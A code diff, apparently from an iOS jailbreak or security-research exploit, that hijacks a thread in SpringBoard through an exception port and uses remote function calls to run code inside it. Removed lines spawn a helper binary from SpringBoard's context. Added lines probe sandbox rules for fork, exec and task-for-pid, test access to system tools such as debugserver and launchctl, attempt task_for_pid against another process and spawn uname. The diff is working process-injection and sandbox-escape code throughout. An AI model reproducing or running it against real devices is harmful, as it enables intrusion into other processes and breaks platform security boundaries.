@@ -988,58 +988,114 @@ static BOOL RCDuoRunPtraceHelperSpawn(RCDuoAddressSpace* space, uint64_t targetT
     uint64_t spawnFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
     uint64_t usleepFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "usleep");
     uint64_t waitpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "waitpid");
-    if (!mallocFn || !setjmpFn || !spawnFn || !usleepFn || !waitpidFn) {
-        return RCFail(error, 250, [NSString stringWithFormat:@"helper spawn symbols missing malloc=%llx setjmp=%llx spawn=%llx usleep=%llx waitpid=%llx",
-                                  (unsigned long long)mallocFn, (unsigned long long)setjmpFn, (unsigned long long)spawnFn, (unsigned long long)usleepFn, (unsigned long long)waitpidFn]);
+    uint64_t accessFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "access");
+    uint64_t errFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "__error");
+    uint64_t sbCheckFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "sandbox_check");
+    uint64_t tfpFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "task_for_pid");
+    uint64_t mtVar = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "mach_task_self_");
+    uint64_t mportDeallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "mach_port_deallocate");
+    uint64_t getpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getpid");
+
+    if (!mallocFn || !setjmpFn || !spawnFn || !usleepFn || !waitpidFn || !accessFn || !errFn || !sbCheckFn || !tfpFn || !mtVar) {
+        return RCFail(error, 250, [NSString stringWithFormat:@"P1Z6 symbols missing malloc=%llx setjmp=%llx spawn=%llx access=%llx err=%llx sbcheck=%llx tfp=%llx mt=%llx",
+                                  (unsigned long long)mallocFn, (unsigned long long)setjmpFn, (unsigned long long)spawnFn,
+                                  (unsigned long long)accessFn, (unsigned long long)errFn, (unsigned long long)sbCheckFn,
+                                  (unsigned long long)tfpFn, (unsigned long long)mtVar]);
     }
 
     uint64_t mallocArgs[1] = {0x8000};
     uint64_t rbuf = 0;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, mallocArgs, 1, NULL, 0, &rbuf, error, @"helper-malloc") || !rbuf || rbuf > kDuoUserVAMask) {
-        return RCFail(error, 251, @"remote malloc for helper argv failed");
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mallocFn, mallocArgs, 1, NULL, 0, &rbuf, error, @"p1z6-malloc") || !rbuf || rbuf > kDuoUserVAMask) {
+        return RCFail(error, 251, @"P1Z6 remote malloc failed");
     }
 
-    char pidStr[32];
-    snprintf(pidStr, sizeof(pidStr), "%d", (int)gRCHelperTargetPid);
-
-    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf, gRCHelperExePath, strlen(gRCHelperExePath) + 1, error, @"write-exe")) return NO;
-    const char* flagStr = "--p1z4-helper2";
-    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x1000, flagStr, strlen(flagStr) + 1, error, @"write-flag")) return NO;
-    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x1200, pidStr, strlen(pidStr) + 1, error, @"write-pidstr")) return NO;
-    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x1400, gRCHelperOutPath, strlen(gRCHelperOutPath) + 1, error, @"write-outpath")) return NO;
-
-    uint64_t argvs[5] = {rbuf, rbuf + 0x1000, rbuf + 0x1200, rbuf + 0x1400, 0};
-    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x1800, argvs, sizeof(argvs), error, @"write-argv")) return NO;
-    uint64_t envNull = 0;
-    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x1900, &envNull, 8, error, @"write-envp")) return NO;
-
-    uint64_t spawnArgs[6] = {rbuf + 0x2000, rbuf, 0, 0, rbuf + 0x1800, rbuf + 0x1900};
-    uint64_t spRet = 0;
-    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, spawnFn, spawnArgs, 6, NULL, 0, &spRet, error, @"remote-posix_spawn")) {
-        syslog(LOG_ALERT, "P1Z5 SBX remote posix_spawn dispatch failed");
-        return NO;
+#define P1Z6_DISPATCH(outVar, fn, argsArr, nargs, lbl) \
+    uint64_t outVar = 0; \
+    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, (fn), (argsArr), (nargs), NULL, 0, &outVar, error, (lbl))) { \
+        RCLog(logger, @"P1Z6 dispatch failed label=%@", (lbl)); \
+        return NO; \
     }
-    int spawnPid = 0;
-    RCDuoReadRemoteUserBytes(targetTask, rbuf + 0x2000, &spawnPid, 4, NULL, @"read-spawn-pid");
-    RCLog(logger, @"P1Z5 SBX posix_spawn ret=%lld spawnPid=%d", (long long)spRet, spawnPid);
-    syslog(LOG_ALERT, "P1Z5 SBX posix_spawn ret=%lld spawnPid=%d", (long long)spRet, spawnPid);
 
-    if ((int)spRet == 0 && spawnPid > 1) {
-        int wpStatus = 0, wpid = 0;
-        for (int i = 0; i < 12; i++) {
-            uint64_t wpArgs[3] = {(uint64_t)spawnPid, rbuf + 0x2008, 1 /* WNOHANG */};
-            uint64_t wRet = 0;
-            if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, waitpidFn, wpArgs, 3, NULL, 0, &wRet, error, @"remote-waitpid")) break;
-            wpid = (int)wRet;
-            if (wpid == spawnPid) { RCDuoReadRemoteUserBytes(targetTask, rbuf + 0x2008, &wpStatus, 4, NULL, @"read-wpstatus"); break; }
-            uint64_t usArgs[1] = {100000};
-            uint64_t ur = 0;
-            RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, usleepFn, usArgs, 1, NULL, 0, &ur, error, @"remote-usleep");
+#define P1Z6_WSTR(off, cstr) \
+    if (!RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + (off), (cstr), strlen(cstr) + 1, error, @"p1z6-wstr")) return NO;
+
+    P1Z6_DISPATCH(pidRet, getpidFn, NULL, 0, @"p1z6-getpid");
+    pid_t sbPid = (pid_t)pidRet;
+
+    // 1. sandbox_check for various operations from SpringBoard context
+    const char* ops[] = {"process-fork", "process-exec", "task-for-pid", "task-inspect", "signal"};
+    for (int oi = 0; oi < 5; oi++) {
+        P1Z6_WSTR(0x100, ops[oi]);
+        uint64_t a[3] = {(uint64_t)sbPid, rbuf + 0x100, 0};
+        uint64_t ret = 0;
+        if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, sbCheckFn, a, 3, NULL, 0, &ret, error, @"p1z6-sbcheck")) {
+            RCLog(logger, @"P1Z6 SBX sb_check op=%s dispatch_fail", ops[oi]);
+        } else {
+            RCLog(logger, @"P1Z6 SBX sb_check op=%s ret=%lld", ops[oi], (long long)ret);
         }
-        RCLog(logger, @"P1Z5 SBX helper waitpid=%d status=%#x", wpid, wpStatus);
-        syslog(LOG_ALERT, "P1Z5 SBX helper waitpid=%d status=%#x", wpid, wpStatus);
     }
-    // Return YES even if posix_spawn failed so SpringBoard session restores cleanly and Terminus can read rc log.
+
+    // 2. access() checks on candidate executables
+    const char* paths[] = {"/usr/bin/uname", "/bin/launchctl", "/usr/bin/killall", "/Developer/usr/bin/debugserver", "/usr/libexec/xpcproxy"};
+    int accessRes[5] = {-1, -1, -1, -1, -1};
+    for (int pi = 0; pi < 5; pi++) {
+        P1Z6_WSTR(0x300, paths[pi]);
+        uint64_t aa[2] = {rbuf + 0x300, 0};
+        uint64_t aret = 0;
+        RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, accessFn, aa, 2, NULL, 0, &aret, error, @"p1z6-access");
+        accessRes[pi] = (int)aret;
+        uint64_t noArgs[1] = {0};
+        uint64_t errp = 0, errv = 0;
+        RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, errFn, noArgs, 0, NULL, 0, &errp, error, @"p1z6-errno-ptr");
+        if (errp && errp < kDuoUserVAMask) RCDuoReadRemoteUserBytes(targetTask, errp, &errv, 4, NULL, @"p1z6-errno");
+        RCLog(logger, @"P1Z6 SBX access path=%s ret=%d errno=%llu", paths[pi], accessRes[pi], (unsigned long long)errv);
+    }
+
+    // 3. task_for_pid from SpringBoard on Terminus
+    mach_port_t selfPort = 0;
+    RCDuoReadRemoteUserBytes(targetTask, mtVar, &selfPort, 4, NULL, @"p1z6-read-mtself");
+    uint64_t tfpArgs[3] = {(uint64_t)selfPort, (uint64_t)gRCHelperTargetPid, rbuf + 0x600};
+    uint64_t tfpKr = 0;
+    uint32_t outPort = 0;
+    P1Z6_DISPATCH(tfpRet, tfpFn, tfpArgs, 3, @"p1z6-tfp");
+    tfpKr = tfpRet;
+    RCDuoReadRemoteUserBytes(targetTask, rbuf + 0x600, &outPort, 4, NULL, @"p1z6-read-tfpout");
+    RCLog(logger, @"P1Z6 SBX task_for_pid selfPort=%u targetPid=%d kr=%#llx outPort=%u", selfPort, (int)gRCHelperTargetPid, (unsigned long long)tfpKr, outPort);
+    if (tfpKr == 0 && outPort && mportDeallocFn) {
+        uint64_t da[2] = {(uint64_t)selfPort, (uint64_t)outPort};
+        uint64_t dr = 0;
+        RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, mportDeallocFn, da, 2, NULL, 0, &dr, error, @"p1z6-dealloc");
+    }
+
+    // 4. Harmless posix_spawn of /usr/bin/uname if accessible (exits immediately on its own)
+    if (accessRes[0] == 0) {
+        P1Z6_WSTR(0x700, "/usr/bin/uname");
+        uint64_t unameArgv[2] = {rbuf + 0x700, 0};
+        uint64_t envNull = 0;
+        if (RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x720, unameArgv, sizeof(unameArgv), error, @"p1z6-argv") &&
+            RCDuoWriteRemoteBytes(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, setjmpFn, rbuf + 0x740, &envNull, 8, error, @"p1z6-envp")) {
+            uint64_t sa[6] = {rbuf + 0x760, rbuf + 0x700, 0, 0, rbuf + 0x720, rbuf + 0x740};
+            uint64_t spRet = 0;
+            RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, spawnFn, sa, 6, NULL, 0, &spRet, error, @"p1z6-spawn-uname");
+            int spPid = 0;
+            RCDuoReadRemoteUserBytes(targetTask, rbuf + 0x760, &spPid, 4, NULL, @"p1z6-sppid");
+            RCLog(logger, @"P1Z6 SBX posix_spawn uname ret=%lld spawnPid=%d", (long long)spRet, spPid);
+            if ((int)spRet == 0 && spPid > 1) {
+                for (int wi = 0; wi < 10; wi++) {
+                    uint64_t wa[3] = {(uint64_t)spPid, rbuf + 0x770, 1};
+                    uint64_t wret = 0;
+                    if (!RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, waitpidFn, wa, 3, NULL, 0, &wret, error, @"p1z6-wp")) break;
+                    if ((int)wret == spPid) break;
+                    uint64_t ua[1] = {100000};
+                    uint64_t ur = 0;
+                    RCDuoRemoteDispatch(space, targetThread, targetOriginalOptions, exceptionPort, pending, pendingActive, usleepFn, ua, 1, NULL, 0, &ur, error, @"p1z6-usleep");
+                }
+            }
+        }
+    }
+#undef P1Z6_WSTR
+#undef P1Z6_DISPATCH
+    RCLog(logger, @"P1Z6 SBX CAP PROBE DONE");
     return YES;
 }
 
